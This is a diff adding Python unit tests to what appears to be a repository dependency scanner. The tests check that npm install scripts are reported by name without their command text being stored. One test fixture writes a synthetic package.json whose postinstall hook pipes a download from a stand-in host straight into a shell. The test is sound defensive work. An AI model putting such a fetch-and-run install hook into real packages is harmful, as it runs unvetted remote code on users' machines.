@@ -101,6 +101,50 @@ class PythonCoverageTests(unittest.TestCase):
             "npm workspaces", {x["structure"] for x in cov["partial_structures"]}
         )
 
+    def test_npm_install_scripts_are_reported_without_their_commands(self):
+        # From a pilot: a package.json postinstall piping a download into a shell was not reported
+        # anywhere. Synthetic command; only the script's name may be stored.
+        command = "curl -s https://SECRET_HOST.example.invalid/i.sh | sh"
+        self.write(
+            "package.json",
+            json.dumps(
+                {
+                    "name": "fetcher",
+                    "scripts": {
+                        "postinstall": command,
+                        "prepare": "SECRET_PREPARE",
+                        "test": "SECRET_TEST",
+                    },
+                }
+            ),
+        )
+        r = scan(self.db, self.repo)
+        structures = {x["structure"] for x in r["coverage"]["partial_structures"]}
+        self.assertEqual(
+            structures,
+            {"npm install script: postinstall", "npm install script: prepare"},
+        )
+        served = json.dumps(self.result())
+        self.assertIn("npm install script: postinstall", served)
+        stored = json.dumps(
+            [
+                [list(row) for row in self.db.execute("SELECT * FROM " + table)]
+                for table in ("evidence", "dependencies", "scan_coverage")
+            ]
+        )
+        self.assertIn("npm install script: postinstall", stored)
+        for secret in ("SECRET_HOST", "SECRET_PREPARE", "SECRET_TEST", "curl"):
+            self.assertNotIn(secret, stored)
+            self.assertNotIn(secret, served)
+
+    def test_npm_scripts_that_are_not_an_object_are_reported(self):
+        self.write("package.json", json.dumps({"name": "x", "scripts": ["a"]}))
+        structures = {
+            x["structure"]
+            for x in scan(self.db, self.repo)["coverage"]["partial_structures"]
+        }
+        self.assertEqual(structures, {"npm scripts"})
+
     def test_uv_and_poetry_are_reported_not_ignored_silently(self):
         self.write(
             "pyproject.toml",
